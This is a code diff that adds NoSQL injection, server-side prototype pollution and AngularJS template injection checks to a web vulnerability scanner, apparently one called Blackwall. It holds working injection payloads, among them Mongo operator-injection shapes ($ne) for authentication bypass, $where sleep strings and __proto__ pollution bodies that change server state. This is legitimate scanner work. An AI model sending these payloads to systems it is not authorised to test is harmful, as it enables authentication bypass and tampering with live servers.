@@ -19,6 +19,16 @@ Checks (each stops at the first confirmed finding for that insertion point):
     reported as tentative.
   * Server-side template injection — ``A*B`` in several template syntaxes, the
     product must appear (and not be in the baseline).
+  * NoSQL injection (MongoDB) — Mongo error signatures after ``' " \\ { $``, boolean JS
+    (``' && '1'=='1`` vs ``'1'=='2``, reflection-clean like SQLi), operator injection
+    (``{"$ne": x}`` / ``p[$ne]=x`` must succeed where the original failed, while a
+    ``$eq`` control must not), time-based ``sleep()`` (serial, noise-gated).
+  * Server-side prototype pollution (JSON bodies only) — ``json spaces`` indentation and the
+    ``status`` of a deliberately broken JSON body, via ``__proto__`` and
+    ``constructor.prototype``. Runs serially after the other checks and always sends a
+    reset; the finding warns that the server's state was modified.
+  * AngularJS client-side template injection — ``{{a*b}}`` reflected raw inside an ng-app
+    page; tentative unless Chromium renders it and shows the product.
   * OS command injection — output (shell arithmetic), time (sleep / ping), OAST.
   * Path traversal / file read — classic, absolute, stripped, URL/double-encoded,
     null-byte and prefix-preserving variants; /etc/passwd or win.ini must appear.
@@ -46,7 +56,9 @@ import html
 import json
 import statistics
 import random
+import os
 import re
+import socket
 import string
 import time
 from dataclasses import dataclass, field
@@ -71,6 +83,21 @@ passive.CATALOG.update({
         "desc": ("Şablon ifadesi sunucuda değerlendiriliyor; çoğu motorda kod çalıştırmaya varır.",
                  "A template expression is evaluated on the server; in most engines this leads to code execution."),
         "fix": ("Kullanıcı girdisini şablon olarak işlemeyin, yalnız veri olarak geçin.", "Never render user input as a template; pass it as data.")},
+    "nosqli": {"sev": "high", "name": ("NoSQL enjeksiyonu", "NoSQL injection"),
+        "desc": ("Parametre bir NoSQL (MongoDB) sorgusunu değiştirebiliyor: operatör ($ne, $regex) ya da JavaScript ($where) enjeksiyonu; kimlik doğrulama atlatma ve veri okuma mümkün.",
+                 "The parameter can change a NoSQL (MongoDB) query: operator ($ne, $regex) or JavaScript ($where) injection; authentication bypass and data theft are possible."),
+        "fix": ("Girdiyi sorguya nesne olarak geçirmeyin; tip doğrulayın (string), operatör anahtarlarını ($...) reddedin, $where/JS kullanmayın.",
+                "Never pass raw input into a query object; enforce types (string), reject operator keys ($...) and avoid $where / server-side JS.")},
+    "sspp": {"sev": "high", "name": ("Sunucu taraflı prototype pollution", "Server-side prototype pollution"),
+        "desc": ("JSON gövdesindeki __proto__ / constructor.prototype anahtarları sunucu sürecinin Object.prototype nesnesini değiştirdi. DİKKAT: tarama sunucu durumunu değiştirdi (geri alma denendi; kalıcıysa uygulamayı yeniden başlatın).",
+                 "__proto__ / constructor.prototype keys in a JSON body changed Object.prototype in the server process. WARNING: the scan modified server state (a reset was attempted; restart the application if the change persists)."),
+        "fix": ("Birleştirme/klonlama kodunda __proto__, constructor ve prototype anahtarlarını reddedin; Object.create(null) ya da Map kullanın; güncel kütüphane sürümleri.",
+                "Reject __proto__, constructor and prototype keys in merge/clone code; use Object.create(null) or Map; update the libraries.")},
+    "csti": {"sev": "medium", "name": ("AngularJS istemci taraflı şablon enjeksiyonu", "AngularJS client-side template injection"),
+        "desc": ("Yansıyan değer bir AngularJS (ng-app) bölgesinde ham {{ }} ifadesi olarak dönüyor; AngularJS ifadeyi değerlendirir ve sandbox kaçışıyla XSS'e varılır.",
+                 "The reflected value comes back as a raw {{ }} expression inside an AngularJS (ng-app) region; AngularJS evaluates it and a sandbox escape leads to XSS."),
+        "fix": ("Kullanıcı girdisini ng-app bölgesine koymayın ya da ng-non-bindable ile işaretleyin; sunucuda {{ ve }} kaçışlayın; AngularJS'i güncelleyin/kaldırın.",
+                "Keep user input out of ng-app regions or mark it ng-non-bindable; escape {{ and }} on the server; upgrade or drop AngularJS.")},
     "cmdi": {"sev": "high", "name": ("İşletim sistemi komut enjeksiyonu", "OS command injection"),
         "desc": ("Parametre bir kabuk komutuna giriyor; sunucuda komut çalıştırılabilir.",
                  "The parameter reaches a shell command; arbitrary commands can run on the server."),
@@ -111,7 +138,7 @@ passive.CATALOG.update({
         "fix": ("Header değerlerinden CR/LF karakterlerini temizleyin.", "Strip CR/LF from header values.")},
 })
 
-CHECKS = ("sqli", "xss", "bxss", "ssti", "cmdi", "traversal", "xxe", "ssrf", "redirect", "crlf")
+CHECKS = ("sqli", "xss", "bxss", "ssti", "nosqli", "sspp", "csti", "cmdi", "traversal", "xxe", "ssrf", "redirect", "crlf")
 IP_KINDS = ("query", "body", "cookie", "header", "path", "nested")
 URLISH_NAMES = re.compile(r"(?i)(url|uri|link|href|src|dest|redirect|redir|next|return|goto|target|feed|host|"
                           r"site|domain|callback|webhook|image|img|path|file|stockapi|api)")
@@ -456,10 +483,16 @@ class Ctx:
     sleep_s: int = 5
     time_checks: bool = True
     timing_base: float = 0.0          # median baseline latency (s), set before timing checks
+    # Renders a URL in headless Chromium and returns the page text (None: no browser).
+    render: Optional[Callable[[str], Awaitable[Optional[str]]]] = None
 
     async def attack(self, ip: InsertionPoint, value: str, raw: bool = False) -> Resp:
         url, headers, body = build(self.base, ip, value, raw)
         return await self.send(url, headers, body)
+
+    async def send_body(self, body: bytes) -> Resp:
+        """The base request with another body (everything else, scope and pacing included, as is)."""
+        return await self.send(self.base.url, list(self.base.headers), body)
 
 
 def _snippet(text: str, needle: str, pad: int = 80) -> str:
@@ -511,18 +544,20 @@ async def check_sqli(c: Ctx, ip: InsertionPoint) -> None:
 
 
 # -- time-based checks --------------------------------------------------------------------
-# "{N}" is the delay in seconds, "{N1}" the delay + 1 (ping counts). Our own constants.
+# "{N}" is the delay in seconds, "{N1}" the delay + 1 (ping counts), "{MS}" milliseconds.
+# Our own constants.
 SQLI_TIME_FORMS = ("'||pg_sleep({N})--", "' AND SLEEP({N})-- -", "'; WAITFOR DELAY '0:0:{N}'--",
                    "'||dbms_pipe.receive_message(('a'),{N})--", "' AND (SELECT {N} FROM (SELECT SLEEP({N}))x)-- -")
 SQLI_TIME_FORMS_NUM = (" AND SLEEP({N})", ";SELECT pg_sleep({N})--")
 CMDI_TIME_FORMS = ("||ping -c {N1} 127.0.0.1||", ";sleep {N};", "|sleep {N}", "$(sleep {N})", "`sleep {N}`",
                    "&& sleep {N} &&", "& ping -n {N1} 127.0.0.1 &")
+NOSQLI_TIME_FORMS = ("';sleep({MS});'", "'||sleep({MS})||'", "' && sleep({MS}) && '1'=='1")
 TIMING_SAMPLES = 5            # baseline requests that measure the target's own jitter
 TIMING_NOISE_RATIO = 0.25     # skip timing when the jitter exceeds this share of the short delay
 
 
 def _fill(form: str, n: int) -> str:
-    return form.replace("{N1}", str(n + 1)).replace("{N}", str(n))
+    return form.replace("{N1}", str(n + 1)).replace("{N}", str(n)).replace("{MS}", str(n * 1000))
 
 
 def timing_delays(sleep_s: int) -> tuple[int, int]:
@@ -579,7 +614,18 @@ async def check_cmdi_time(c: Ctx, ip: InsertionPoint) -> None:
             return
 
 
-TIME_CHECK_FUNCS = {"sqli": check_sqli_time, "cmdi": check_cmdi_time}
+async def check_nosqli_time(c: Ctx, ip: InsertionPoint) -> None:
+    """MongoDB ``$where`` JavaScript ``sleep(ms)``: same sequential / control / proportional gate."""
+    for form in NOSQLI_TIME_FORMS:
+        ev = await _timed(c, ip, form)
+        if ev:
+            p = ip.value + _fill(form, c.sleep_s)
+            r = await c.attack(ip, p)
+            c.report("nosqli", ip, p, ev, r, "firm")
+            return
+
+
+TIME_CHECK_FUNCS = {"sqli": check_sqli_time, "cmdi": check_cmdi_time, "nosqli": check_nosqli_time}
 
 
 # -- reflected XSS: where does the reflection land? ---------------------------------------
@@ -763,6 +809,305 @@ async def check_ssti(c: Ctx, ip: InsertionPoint) -> None:
                 return
 
 
+# -- NoSQL injection (MongoDB) -------------------------------------------------------------
+MONGO_ERRORS = re.compile(
+    r"(?i)MongoError|MongoServerError|MongoParseError|MongoDB|BSONError|\bBSON\b|"
+    r"\$where\b|\$regex requires|unknown (?:top level )?operator|CastError: Cast to|E11000 duplicate key|"
+    r"can't canonicalize query|JSInterpreterFailure|\bBadValue\b")
+# Generic JS/Python syntax errors: only a weak hint (any JSON parser or template can say this).
+MONGO_WEAK = re.compile(r"(?i)SyntaxError: (?:unterminated string|missing|invalid|unexpected)|unterminated string literal")
+# ... and never a hint when the message comes from a JSON parser or Python itself.
+_NOT_MONGO_SYNTAX = re.compile(r"(?i)JSON|Traceback \(most recent|File \"[^\"]+\.py\"|invalid syntax|Unexpected (?:token|end)")
+NOSQLI_AND = (("' && '1'=='1", "' && '1'=='2"), ("' && 'bw'=='bw", "' && 'bw'=='wb"))     # (true, false)
+NOSQLI_OR = (("'||'1'=='1", "'||'1'=='2"), ("'||'bw'=='bw", "'||'bw'=='wb"))              # (true, false)
+
+
+def _op_request(base: Base, ip: InsertionPoint, op: str, val: str) -> Optional[tuple[str, list, bytes]]:
+    """The base request with ``ip`` replaced by the operator ``{op: val}`` — a JSON object
+    in a JSON body, ``name[op]=val`` in a query string / urlencoded body."""
+    if ip.layers:
+        return None
+    url, headers, body = base.url, list(base.headers), base.body
+    if ip.kind == "json":
+        obj = json.loads(body)
+        obj[ip.name] = {op: val}
+        return url, headers, json.dumps(obj).encode("utf-8")
+    if ip.kind in ("query", "body"):
+        src = urlsplit(url).query if ip.kind == "query" else body.decode("utf-8", "replace")
+        parts = src.split("&")
+        n = -1
+        for i, p in enumerate(parts):
+            if p == "" and src == "":
+                continue
+            n += 1
+            if n == ip.index:
+                parts[i] = f"{p.split('=', 1)[0]}[{op}]={_enc(val)}"
+                break
+        else:
+            return None
+        new = "&".join(parts)
+        if ip.kind == "query":
+            sp = urlsplit(url)
+            return urlunsplit((sp.scheme, sp.netloc, sp.path, new, sp.fragment)), headers, body
+        return url, headers, new.encode("utf-8")
+    return None
+
+
+def _same_as_baseline(c: Ctx, r: Resp, payloads: list[str]) -> bool:
+    if r.error or r.status != c.baseline.status:
+        return False
+    return not c.stable or similar(r, c.baseline, payloads)
+
+
+def _success_like(c: Ctx, r: Resp, payloads: list[str]) -> bool:
+    """An answer that is no error and differs from the (failed) baseline: another status
+    (401 → 200 / 302), a new session cookie, or - on a stable page - another body."""
+    if r.error or r.status is None or r.status >= 400 or MONGO_ERRORS.search(r.text):
+        return False
+    b = c.baseline
+    if r.status != b.status or (r.header("set-cookie") and not b.header("set-cookie")):
+        return True
+    return c.stable and not similar(r, b, payloads)
+
+
+async def _nosqli_operator(c: Ctx, ip: InsertionPoint) -> None:
+    if ip.kind not in ("json", "query", "body") or ip.layers:
+        return
+    rv, cv = "bw" + _rand(8), "bw" + _rand(8)
+    pl = [rv, cv, "$ne", "$eq", "$regex"]
+
+    async def go(op: str, val: str) -> Resp:
+        return await c.send(*_op_request(c.base, ip, op, val))
+
+    r_ne = await go("$ne", rv)
+    if not _success_like(c, r_ne, pl):
+        return
+    # control: the same shape with an operator that must NOT match leaves the answer as it was
+    r_eq = await go("$eq", cv)
+    if not _same_as_baseline(c, r_eq, pl) or similar(r_ne, r_eq, pl):
+        return
+    r_re = await go("$regex", ".*")
+    both = _success_like(c, r_re, pl) and not similar(r_re, r_eq, pl)
+    shape = (f'{{"$ne": "{rv}"}}' if ip.kind == "json" else f"{ip.name}[$ne]={rv}")
+    c.report("nosqli", ip, shape,
+             f"operator injection: $ne → {r_ne.status}, {len(r_ne.text)} B (baseline {c.baseline.status}, "
+             f"{len(c.baseline.text)} B); $eq control → baseline-like; "
+             + ("$regex .* → also differs from the control" if both else "$regex .* did not confirm"),
+             r_ne, "firm" if both else "tentative")
+
+
+async def check_nosqli(c: Ctx, ip: InsertionPoint) -> None:
+    if not MONGO_ERRORS.search(c.baseline.text):
+        for q in ("'", '"', "\\", "{", "$", "';"):
+            r = await c.attack(ip, ip.value + q)
+            m = MONGO_ERRORS.search(r.text)
+            if m:
+                c.report("nosqli", ip, ip.value + q, f"error-based: {_snippet(r.text, m.group(0))}", r, "firm")
+                return
+            w = MONGO_WEAK.search(r.text)
+            if w and not _NOT_MONGO_SYNTAX.search(r.text) and not MONGO_WEAK.search(c.baseline.text):
+                c.report("nosqli", ip, ip.value + q,
+                         f"generic syntax error (no Mongo-specific signature): {_snippet(r.text, w.group(0))}",
+                         r, "tentative")
+                return
+    if c.stable:
+        # AND: true ≈ baseline, false differs. OR: false ≈ baseline, true differs. Two
+        # independent pairs of one form must both hold; reflections are removed first.
+        for forms, mode in ((NOSQLI_AND, "&&"), (NOSQLI_OR, "||")):
+            last = None
+            for t, f in forms:
+                rt = await c.attack(ip, ip.value + t)
+                rf = await c.attack(ip, ip.value + f)
+                keep, other = (rt, rf) if mode == "&&" else (rf, rt)
+                if (similar(keep, c.baseline, [t, f]) and not similar(other, c.baseline, [t, f])
+                        and not similar(rf, rt, [t, f])):
+                    last = (t, f, rt, rf)
+                else:
+                    last = None
+                    break
+            if last:
+                t, f, rt, rf = last
+                c.report("nosqli", ip, ip.value + t,
+                         f"boolean JS ({mode}): '{t}' → {rt.status}, {len(rt.text)} B; '{f}' → {rf.status}, "
+                         f"{len(rf.text)} B; baseline {c.baseline.status}, {len(c.baseline.text)} B",
+                         rt if mode == "||" else rf, "firm")
+                return
+    await _nosqli_operator(c, ip)
+    # (time-based $where sleep: check_nosqli_time, run later on its own)
+
+
+# -- server-side prototype pollution -------------------------------------------------------
+SSPP_WARNING = ("WARNING: the scan changed the server's state (Object.prototype of the running process). "
+                "A reset request was sent; {reset}. Restart the application if the change persists.")
+_PROTO_FORMS = (("__proto__", lambda props: {"__proto__": props}),
+                ("constructor.prototype", lambda props: {"constructor": {"prototype": props}}))
+_BROKEN_JSON = b'{"bw":"x",'
+
+
+def _is_json(text: str) -> bool:
+    try:
+        json.loads(text)
+        return True
+    except ValueError:
+        return False
+
+
+def _indented(text: str, n: int) -> bool:
+    """Pretty-printed JSON whose top-level keys sit exactly ``n`` spaces in."""
+    return bool(re.search(r"\n {%d}(?! )\S" % n, text)) and _is_json(text)
+
+
+async def check_sspp(c: Ctx, ip: InsertionPoint) -> None:
+    """Harmless detection (PortSwigger): ``json spaces`` changes the indentation of later JSON
+    responses; ``status`` changes the status of a deliberately broken JSON body. Every
+    probe is reverted. Run serially, once per request, with nothing else of the scan on
+    the wire."""
+    try:
+        orig = json.loads(c.base.body)
+    except ValueError:
+        return
+    if not isinstance(orig, dict):
+        return
+
+    def poisoned(wrap, props: dict) -> bytes:
+        return json.dumps({**orig, **wrap(props)}).encode("utf-8")
+
+    # A. json spaces ------------------------------------------------------------------
+    n = random.randint(5, 10)                      # JSON.stringify caps the indent at 10
+    if _is_json(c.baseline.text) and not _indented(c.baseline.text, n):
+        for label, wrap in _PROTO_FORMS:
+            r1 = await c.send_body(poisoned(wrap, {"json spaces": n}))
+            if r1.error:
+                return
+            hit = restored = None
+            try:
+                r2 = await c.send_body(c.base.body)
+                hit = r2 if _indented(r2.text, n) else None
+            finally:
+                await c.send_body(poisoned(wrap, {"json spaces": ""}))
+                after = await c.send_body(c.base.body)
+                restored = not _indented(after.text, n)
+            if hit is not None:
+                reset = "the indentation went back to normal" if restored else "the indentation did NOT go back to normal"
+                c.report("sspp", ip, poisoned(wrap, {"json spaces": n}).decode()[:300],
+                         f"{label}: after the polluting request, the unmodified request returned JSON "
+                         f"indented by {n} spaces (baseline: not indented).\n" + SSPP_WARNING.format(reset=reset),
+                         hit, "firm")
+                return
+    # B. status ----------------------------------------------------------------------------
+    s0 = await c.send_body(_BROKEN_JSON)
+    if s0.error or s0.status is None or s0.status == 555:
+        return
+    for label, wrap in _PROTO_FORMS:
+        r1 = await c.send_body(poisoned(wrap, {"status": 555, "statusCode": 555}))
+        if r1.error:
+            return
+        try:
+            r2 = await c.send_body(_BROKEN_JSON)
+        finally:
+            await c.send_body(poisoned(wrap, {"status": "", "statusCode": ""}))
+            after = await c.send_body(_BROKEN_JSON)
+        if r2.status == 555:
+            reset = ("the error status went back to " + str(after.status)) if after.status != 555 \
+                else "the error status did NOT go back to normal"
+            c.report("sspp", ip, poisoned(wrap, {"status": 555}).decode()[:300],
+                     f"{label}: a broken JSON body answered {s0.status} before and {r2.status} after the "
+                     f"polluting request.\n" + SSPP_WARNING.format(reset=reset), r2, "firm")
+            return
+
+
+# -- AngularJS client-side template injection ----------------------------------------------
+_ANGULAR_PAGE = re.compile(r"(?i)\b(?:data-|x-)?ng[-:]app\b|angular(?:\.min)?\.js|angularjs")
+_NG_APP_TAG = re.compile(r"(?i)<[a-z][^>]*\b(?:data-|x-)?ng[-:]app\b[^>]*>")
+_RENDER_JS = ("(function(){var c=document.body?document.body.cloneNode(true):null;if(!c)return '';"
+              "c.querySelectorAll('script,style,textarea,noscript').forEach(function(e){e.remove()});"
+              "return c.textContent;})()")
+
+
+def render_text(url: str, proxy: str, timeout: float = 15.0) -> str:
+    """Text of ``url`` after headless Chromium (through Blackwall's proxy) has run its scripts."""
+    from blackwall import cdp
+    with cdp.Browser(proxy, timeout=timeout + 10) as b:
+        s = b.new_page()
+        mark = b.mark()
+        b.call("Page.navigate", {"url": url}, s)
+        b.wait_event("Page.loadEventFired", s, mark, timeout)
+        time.sleep(1.0)                              # AngularJS bootstraps after DOMContentLoaded
+        res = b.call("Runtime.evaluate", {"expression": _RENDER_JS, "returnByValue": True}, s)
+    return str(res.get("result", {}).get("value") or "")
+
+
+SLOW_SCAN = object()   # render() result: skipped because the scan is paced (delay_ms > 0)
+_LOGIN_PAGE = re.compile(r"(?i)\b(?:log\s?in|sign\s?in|password|giriş|şifre)\b")
+
+
+def _make_renderer(job: dict) -> Callable[[str], Awaitable[Optional[str]]]:
+    async def render(url: str) -> Optional[str]:
+        from blackwall import browser, config
+        if job.get("delay_ms"):
+            return SLOW_SCAN       # the user asked for a slow scan: Chromium's own requests would ignore the pace
+        if job.get("state", "running") != "running":
+            return None
+        try:
+            port = int(os.environ.get("PROXY_PORT", "8080"))
+            if not browser.find_browser() or not config.host_in_strict_scope(urlsplit(url).hostname or "", job["scope"]):
+                return None
+            with socket.create_connection(("127.0.0.1", port), timeout=1):
+                pass
+            return await asyncio.to_thread(render_text, url, f"http://127.0.0.1:{port}")
+        except Exception:  # noqa: BLE001 — no browser / proxy / render: the finding stays tentative
+            return None
+    return render
+
+
+async def check_csti(c: Ctx, ip: InsertionPoint) -> None:
+    canary = "bw" + _rand(8)
+    r = await c.attack(ip, ip.value + canary)
+    if canary not in r.text or not (_ANGULAR_PAGE.search(r.text) or _ANGULAR_PAGE.search(c.baseline.text)):
+        return
+    a, b = random.randint(101, 499), random.randint(501, 997)
+    prod, expr = str(a * b), "{{%d*%d}}" % (a, b)
+    if prod in c.baseline.text:
+        return
+    payload = ip.value + expr
+    rr = await c.attack(ip, payload)
+    if prod in rr.text:
+        return                                       # evaluated server side: that is SSTI, not this check
+    app = _NG_APP_TAG.search(rr.text)
+    where = ""
+    for i, m in enumerate(re.finditer(re.escape(expr), rr.text)):
+        if i >= 10:
+            break
+        if xss_context(rr.text, m.start()).kind not in ("html", "attr"):
+            continue
+        if app and m.start() >= app.start():
+            where = "inside the ng-app region"
+            break
+        if not app and not where:
+            where = "AngularJS is loaded but no ng-app was found (manual bootstrap?)"
+    if not where:
+        return
+    ev = f"'{expr}' reflected raw {where}: {_snippet(rr.text, expr, 60)}"
+    if ip.kind in ("query", "path") and c.base.method.upper() == "GET" and c.render is not None:
+        text = await c.render(build(c.base, ip, payload)[0])
+        if text is None:
+            ev += "; no browser available to render it, verify by hand"
+        elif text is SLOW_SCAN:
+            ev += "; not rendered because a request delay is set (slow scan), verify by hand"
+        elif prod in text:
+            c.report("csti", ip, payload, ev + f"; Chromium rendered it (without a session): {a}*{b} = {prod}", rr, "firm")
+            return
+        elif _LOGIN_PAGE.search(text) and not _LOGIN_PAGE.search(c.baseline.text):
+            ev += (f"; Chromium rendered the page without a session (unauthenticated) and landed on what looks "
+                   f"like a login page, so {prod} could not appear: verify by hand while logged in")
+        else:
+            ev += (f"; Chromium rendered the page without a session (unauthenticated) but {prod} did not appear "
+                   f"(CSP / ng-csp / not compiled, or the page needs a login?)")
+    else:
+        ev += "; not verified in a browser (only GET query/path points are rendered)"
+    c.report("csti", ip, payload, ev, rr, "tentative")
+
+
 async def check_cmdi(c: Ctx, ip: InsertionPoint) -> None:
     a, b = random.randint(1000, 9999), random.randint(1000, 9999)
     prod = str(a * b)
@@ -886,6 +1231,7 @@ async def check_crlf(c: Ctx, ip: InsertionPoint) -> None:
 
 CHECK_FUNCS = {
     "sqli": check_sqli, "xss": check_xss, "ssti": check_ssti, "cmdi": check_cmdi,
+    "nosqli": check_nosqli, "csti": check_csti,   # "sspp" runs serially, see scan_request
     "traversal": check_traversal, "ssrf": check_ssrf, "bxss": check_bxss, "redirect": check_redirect, "crlf": check_crlf,
 }
 
@@ -906,7 +1252,8 @@ async def scan_request(job: dict, base: Base, send, report, oast_new) -> None:
         report(itype, ip, *args, **kwargs)
 
     ctx = Ctx(base=base, send=send, report=report_hit, oast_new=oast_new, baseline=b1,
-              stable=similar(b1, b2), sleep_s=job["sleep_s"], time_checks=job["time_checks"])
+              stable=similar(b1, b2), sleep_s=job["sleep_s"], time_checks=job["time_checks"],
+              render=_make_renderer(job))
     if not ctx.stable:
         job["log"].append(f"unstable response (boolean checks skipped): {base.url}")
     points = insertion_points(base, tuple(job["insertion_points"]), job.get("headers") or ())
@@ -937,7 +1284,7 @@ async def scan_request(job: dict, base: Base, send, report, oast_new) -> None:
                             if ip.kind not in ("header", "cookie"):
                                 await check_xinclude(ctx, ip)
                             continue
-                        if name == "traversal" and ip.kind == "header":
+                        if name == "sspp" or (name == "traversal" and ip.kind == "header"):
                             continue
                         await CHECK_FUNCS[name](ctx, ip)
                 await _run_plugins(job, ctx, ip, report_hit)
@@ -947,7 +1294,20 @@ async def scan_request(job: dict, base: Base, send, report, oast_new) -> None:
                 job["points_done"] += 1
 
     await asyncio.gather(*(one(ip) for ip in points))
+    await _scan_sspp(job, ctx, points)
     await _scan_timing(job, ctx, [ip for ip in points if ip.kind != "xml"], found)
+
+
+async def _scan_sspp(job: dict, ctx: Ctx, points: list[InsertionPoint]) -> None:
+    """Prototype pollution changes server state: once per JSON request, serially, after the rest."""
+    ip = next((p for p in points if p.kind == "json" and not p.layers), None)
+    if "sspp" not in job["checks"] or ip is None or job["state"] != "running":
+        return
+    job["current"] = f"{ctx.base.method} {urlsplit(ctx.base.url).path} · server-side prototype pollution"
+    try:
+        await check_sspp(ctx, ip)
+    except Exception as exc:  # noqa: BLE001
+        job["log"].append(f"sspp: {type(exc).__name__}: {exc}")
 
 
 async def _scan_timing(job: dict, ctx: Ctx, points: list[InsertionPoint], found: set) -> None:
